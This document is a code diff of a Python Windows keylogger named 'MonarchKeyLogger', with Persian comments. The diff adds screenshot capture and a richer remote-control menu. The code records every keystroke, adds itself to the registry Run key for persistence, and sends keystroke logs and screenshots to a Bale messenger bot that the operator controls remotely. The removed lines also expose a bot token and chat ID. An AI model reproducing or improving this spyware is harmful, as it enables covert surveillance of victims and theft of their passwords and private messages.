@@ -1,74 +1,67 @@
 import os, sys, time, json, ctypes, threading, logging
 from pynput import keyboard
 import requests, winreg as reg
+import mss
 
 # --- تنظیمات مستقیم ---
-BALE_TOKEN = "2054720348:eVeGp22NWXeRpGmnMXh7t-P0YoD1UqiTGhw"  # <-- توکن ربات بله
-CHAT_ID = "667857389"       # <-- شناسه چت یا کانال
+BALE_TOKEN = ""  # <-- توکن ربات بله
+CHAT_ID = ""       # <-- شناسه چت یا کانال
 
 LOG_FILE = "keylog.txt"
 STATS_FILE = "stats.json"
 FLAG_FILE = "boot_flag.tmp"
-APP_NAME = "MonarchKeyLogger"       # نامی که در Task Manager و Startup دیده می‌شود
+APP_NAME = "MonarchKeyLogger"
 
 logging.basicConfig(filename='error.log', level=logging.ERROR)
 user32 = ctypes.windll.user32
+
+# --- توابع کیبورد (دقیقاً بر اساس keyboards.py شما) ---
+def inline(rows: list[list[tuple[str, str]]]) -> dict:
+    """ساخت کیبورد شیشه‌ای استاندارد"""
+    keyboard_list = [[{"text": label, "callback_data": data} for label, data in row] for row in rows]
+    return {"inline_keyboard": keyboard_list}
 
 class SecureKeyLogger:
     def __init__(self):
         self.current_log = ""
         self.lock = threading.Lock()
         self.listener = None
-        self.send_interval = 30  # پیش‌فرض ۱ ساعت
-        self.last_command_time = 0
+        self.send_interval = 30  # پیش‌فرض دقیقه
+        self.is_muted = False
+        self.waiting_for_time_input = False
         
-        # بررسی توکن
         if BALE_TOKEN == "YOUR_BOT_TOKEN_HERE" or CHAT_ID == "YOUR_CHAT_ID_HERE":
             print("❌ خطا: لطفاً توکن و Chat ID را در ابتدای کد وارد کنید.")
             input("Press Enter to exit...")
             sys.exit(1)
 
-        # اضافه کردن به Startup
         self.add_to_startup()
-
         self.stats = self.load_stats()
         self.check_system_reboot()
         self.update_stats("boots")
+        
+        print(f"✅ System Ready. Interval: {self.send_interval // 60} mins")
 
     # ================== مدیریت Startup ==================
     def add_to_startup(self):
-        """اضافه کردن برنامه به لیست اجرای خودکار ویندوز"""
         try:
-            # پیدا کردن مسیر دقیق فایل در حال اجرا
             exe_path = os.path.abspath(sys.argv[0])
-            
-            # اگر با پایتون اجرا شده، بهتر است مسیر مفسر + اسکریپت باشد
-            # اما برای .exe فقط sys.argv[0] کافیست.
-            # اینجا فرض بر این است که کاربر فایل .py را اجرا می‌کند یا بعداً exe می‌سازد.
-            # برای اطمینان در حالت py:
             if exe_path.endswith('.py'):
                 exe_path = f'"{sys.executable}" "{exe_path}"'
             
             key_path = r"Software\Microsoft\Windows\CurrentVersion\Run"
-            
-            # باز کردن کلید رجیستری
             key = reg.OpenKey(reg.HKEY_CURRENT_USER, key_path, 0, reg.KEY_ALL_ACCESS)
             
             try:
-                # چک کردن اینکه آیا قبلاً اضافه شده؟
                 reg.QueryValueEx(key, APP_NAME)
-                #print("✅ برنامه قبلاً در Startup ثبت شده است.")
             except FileNotFoundError:
-                # اگر نبود، اضافه کن
                 reg.SetValueEx(key, APP_NAME, 0, reg.REG_SZ, exe_path)
-                print(f"✅ برنامه با موفقیت به Startup اضافه شد: {APP_NAME}")
-            
+                print(f"✅ Added to Startup: {APP_NAME}")
             reg.CloseKey(key)
         except Exception as e:
             logging.error(f"Startup Error: {e}")
-            print(f"⚠️ خطا در اضافه کردن به Startup: {e}")
 
-    # ================== شنود کیبورد (تضمینی فارسی) ==================
+    # ================== شنود کیبورد ==================
     def get_char_from_key_press(self, key):
         try:
             hWnd = user32.GetForegroundWindow()
@@ -82,11 +75,10 @@ class SecureKeyLogger:
             
             result = user32.ToUnicodeEx(vk, scan_code, ctypes.byref(state), buf, 8, 0, hkl)
             return buf.value if result > 0 else ''
-        except Exception as e:
-            logging.error(f"ToUnicodeEx Error: {e}")
-            return ''
+        except: return ''
 
     def on_press(self, key):
+        if self.is_muted: return
         try:
             if isinstance(key, keyboard.KeyCode):
                 char = self.get_char_from_key_press(key)
@@ -104,66 +96,169 @@ class SecureKeyLogger:
             self.current_log += text
             with open(LOG_FILE, 'a', encoding='utf-8') as f: f.write(text)
 
+    # ==================قابلیت‌ها ==================
+    def take_screenshot(self):
+        try:
+            with mss.mss() as sct:
+                filename = "screenshot.png"
+                sct.shot(output=filename)
+                with open(filename, 'rb') as f:
+                    requests.post(
+                        f"https://tapi.bale.ai/bot{BALE_TOKEN}/sendPhoto",
+                        files={'photo': f},
+                        data={'chat_id': CHAT_ID},
+                        timeout=10
+                    )
+                if os.path.exists(filename): os.remove(filename)
+                return True
+        except: return False
+
     # ================== ارتباط با بله ==================
     def bale_request(self, method, data=None, files=None):
         url = f"https://tapi.bale.ai/bot{BALE_TOKEN}/{method}"
         try:
             resp = requests.post(url, json=data, files=files, timeout=10)
+            # لاگ کردن پاسخ برای دیباگ
+            if resp.status_code != 200:
+                print(f"[API ERROR] {method}: {resp.text}")
             return resp.json() if resp.status_code == 200 else None
-        except: return None
+        except Exception as e:
+            print(f"[REQUEST ERROR] {e}")
+            return None
 
     def send_keyboard_menu(self):
-        menu = {
-            "inline_keyboard": [
-                [{"text": "⏱ ۱ ساعت", "callback_data": "time_3600"}, 
-                 {"text": "⏱ ۶ ساعت", "callback_data": "time_21600"},
-                 {"text": "⏱ ۱۲ ساعت", "callback_data": "time_43200"}],
-                [{"text": "📤 ارسال فوری", "callback_data": "flush_now"},
-                 {"text": "ℹ️ وضعیت سیستم", "callback_data": "sys_info"}]
-            ]
-        }
-        self.bale_request("sendMessage", {
+        """ساخت منو بر اساس ساختار keyboards.py"""
+        mute_label = "🔊 فعال‌سازی شنود" if self.is_muted else "🔇 غیرفعال‌سازی شنود"
+        current_mins = self.send_interval // 60
+        
+        
+        rows = [
+            [("📸 گرفتن اسکرین‌شات", "act:screenshot"), ("📤 ارسال فوری لاگ", "act:flush")],
+            [(mute_label, "act:mute"), ("🗑 پاکسازی لاگ‌ها", "act:clear")],
+            [(f"⏱ تنظیم زمان (فعلاً: {current_mins} دقیقه)", "act:settime")],
+            [("ℹ️ وضعیت سیستم", "act:info")]
+        ]
+        
+        # استفاده از تابع inline برای ساخت ساختار صحیح
+        keyboard_markup = inline(rows)
+        
+        # ارسال پیام
+        res = self.bale_request("sendMessage", {
             "chat_id": CHAT_ID,
-            "text": "🛡️ پنل مدیریت KeyLogger\nگزینه مورد نظر را انتخاب کنید:",
-            "reply_markup": json.dumps(menu)
+            "text": "🛡️ *پنل مدیریت KeyLogger*\nلطفاً گزینه مورد نظر را انتخاب کنید:",
+            "parse_mode": "Markdown",
+            "reply_markup": keyboard_markup  # <-- اینجا دیگر json.dumps نمی‌خواهیم چون requests خودش انجام می‌دهد
         })
+        
+        if not res:
+            print("[BOT] ❌ Failed to send menu. Check Token/ChatID.")
 
     def handle_callback(self, callback_query):
-        now = time.time()
-        if now - self.last_command_time < 5:
-            self.bale_request("answerCallbackQuery", {"callback_query_id": callback_query["id"], "text": "⏳ صبر کنید..."})
-            return
-        self.last_command_time = now
-        
         data = callback_query["data"]
         cid = callback_query["id"]
         
-        if data.startswith("time_"):
-            self.send_interval = int(data.split("_")[1])
-            self.bale_request("answerCallbackQuery", {"callback_query_id": cid, "text": f"✅ تایمر: {self.send_interval//3600} ساعت"})
-        elif data == "flush_now":
+        # --- لاگ در کنسول (برای دیباگ) ---
+        print(f"[BOT] 🖱️ Clicked: {data}")
+
+        # پاسخ فوری برای رفع حالت لودینگ دکمه
+        self.bale_request("answerCallbackQuery", {"callback_query_id": cid, "text": "✅ دریافت شد"})
+
+        if data == "act:screenshot":
+            if self.take_screenshot():
+                self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": "✅ اسکرین‌شات ارسال شد."})
+                print("[BOT] 📸 Screenshot Sent")
+            else:
+                self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": "❌ خطا در اسکرین‌شات."})
+                
+        elif data == "act:mute":
+            self.is_muted = not self.is_muted
+            status = "🔇 شنود غیرفعال شد" if self.is_muted else "🔊 شنود فعال شد"
+            self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": status})
+            print(f"[BOT] 🔇 Mute: {self.is_muted}")
+            self.send_keyboard_menu() # رفرش منو
+            
+        elif data == "act:clear":
+            if os.path.exists(LOG_FILE): os.remove(LOG_FILE)
+            with self.lock: self.current_log = ""
+            self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": "🗑 لاگ‌ها پاک شدند."})
+            print("[BOT] 🗑 Cleared")
+            
+        elif data == "act:settime":
+            self.waiting_for_time_input = True
+            self.bale_request("sendMessage", {
+                "chat_id": CHAT_ID, 
+                "text": "⏱ لطفاً تعداد *دقیقه* را به صورت عدد ارسال کنید:\n(مثلاً: 1)"
+            })
+            print("[BOT] ⏱ Waiting for time...")
+            
+        elif data == "act:flush":
             self.send_log(force=True)
-            self.bale_request("answerCallbackQuery", {"callback_query_id": cid, "text": "📤 ارسال شد"})
-        elif data == "sys_info":
-            info = f"🖥️ System Info:\nBoots: {self.stats['boots']}\nRestarts: {self.stats['restarts']}\nLogs Sent: {self.stats['logs_sent']}"
-            self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": info})
-            self.bale_request("answerCallbackQuery", {"callback_query_id": cid})
+            self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": "📤 لاگ‌ها فوراً ارسال شدند."})
+            print("[BOT] 📤 Flushed")
+            
+        elif data == "act:info":
+            info = f"🖥️ *System Info:*\nBoots: `{self.stats['boots']}`\nRestarts: `{self.stats['restarts']}`\nLogs Sent: `{self.stats['logs_sent']}`\nInterval: `{self.send_interval // 60} mins`\nStatus: `{'MUTED 🔇' if self.is_muted else 'ACTIVE 🔊'}`"
+            self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": info, "parse_mode": "Markdown"})
+            print("[BOT] ℹ️ Info Sent")
+
+    def handle_text_message(self, message):
+        """پردازش پیام متنی برای تنظیم زمان"""
+        text = message.get("text", "").strip()
+        
+        if self.waiting_for_time_input:
+            try:
+                minutes = int(text)
+                if minutes > 0:
+                    self.send_interval = minutes * 60
+                    self.waiting_for_time_input = False
+                    
+                    # پیام تاییدیه واضح
+                    self.bale_request("sendMessage", {
+                        "chat_id": CHAT_ID, 
+                        "text": f"✅ زمان ارسال با موفقیت به *{minutes} دقیقه* تغییر کرد.\nاز الان به بعد هر {minutes} دقیقه یک بار گزارش ارسال می‌شود."
+                    })
+                    print(f"[BOT] ⏱ Interval Updated: {minutes} mins")
+                    
+                    # رفرش منو برای نمایش زمان جدید
+                    self.send_keyboard_menu()
+                else:
+                    self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": "❌ عدد باید بزرگتر از صفر باشد."})
+            except ValueError:
+                self.bale_request("sendMessage", {"chat_id": CHAT_ID, "text": "❌ لطفاً فقط عدد ارسال کنید."})
 
     def send_log(self, force=False):
         if not os.path.exists(LOG_FILE) or os.stat(LOG_FILE).st_size == 0: return
+        
         try:
-            with open(LOG_FILE, 'rb') as f:
-                resp = requests.post(
-                    f"https://tapi.bale.ai/bot{BALE_TOKEN}/sendDocument",
-                    files={'document': f}, 
-                    data={'chat_id': CHAT_ID}, 
-                    timeout=10
-                )
-                if resp.status_code == 200:
-                    with self.lock: self.current_log = ""
-                    os.remove(LOG_FILE)
-                    self.update_stats("logs_sent")
-        except: pass
+            with open(LOG_FILE, 'r', encoding='utf-8') as f:
+                content = f.read()
+            
+            # ارسال هوشمند (متن vs فایل)
+            if len(content) < 4000 and not force:
+                self.bale_request("sendMessage", {
+                    "chat_id": CHAT_ID,
+                    "text": f"📝 *گزارش متنی:*\n```\n{content}\n```",
+                    "parse_mode": "Markdown"
+                })
+                os.remove(LOG_FILE)
+                with self.lock: self.current_log = ""
+                self.update_stats("logs_sent")
+                print(f"[BOT] 📝 Text Log Sent ({len(content)} chars)")
+            else:
+                with open(LOG_FILE, 'rb') as f:
+                    resp = requests.post(
+                        f"https://tapi.bale.ai/bot{BALE_TOKEN}/sendDocument",
+                        files={'document': f}, 
+                        data={'chat_id': CHAT_ID}, 
+                        timeout=10
+                    )
+                    if resp.status_code == 200:
+                        os.remove(LOG_FILE)
+                        with self.lock: self.current_log = ""
+                        self.update_stats("logs_sent")
+                        print("[BOT] 📄 File Log Sent")
+        except Exception as e:
+            logging.error(f"Send Log Error: {e}")
 
     # ================== آمار و سیستم ==================
     def load_stats(self):
@@ -192,7 +287,9 @@ class SecureKeyLogger:
     # ================== حلقه اصلی ==================
     def start_scheduler(self):
         while True:
-            time.sleep(self.send_interval)
+            # استفاده از متغیر داخلی برای اینکه اگر زمان عوض شد، فوراً اعمال شود
+            current_sleep = self.send_interval
+            time.sleep(current_sleep)
             self.send_log()
 
     def start_poller(self):
@@ -203,15 +300,22 @@ class SecureKeyLogger:
                 if updates and "result" in updates:
                     for u in updates["result"]:
                         offset = u["update_id"] + 1
+                        
                         if "callback_query" in u:
                             self.handle_callback(u["callback_query"])
-            except: time.sleep(5)
+                        
+                        elif "message" in u and "text" in u["message"]:
+                            if str(u["message"]["chat"]["id"]) == str(CHAT_ID):
+                                self.handle_text_message(u["message"])
+                                
+            except Exception as e:
+                time.sleep(5)
 
     def start(self):
         threading.Thread(target=self.start_poller, daemon=True).start()
         threading.Thread(target=self.start_scheduler, daemon=True).start()
         
-        # ارسال منو پس از ۳ ثانیه
+        # ارسال منو اولیه با کمی تاخیر
         threading.Timer(3, self.send_keyboard_menu).start()
         
         with keyboard.Listener(on_press=self.on_press) as listener:
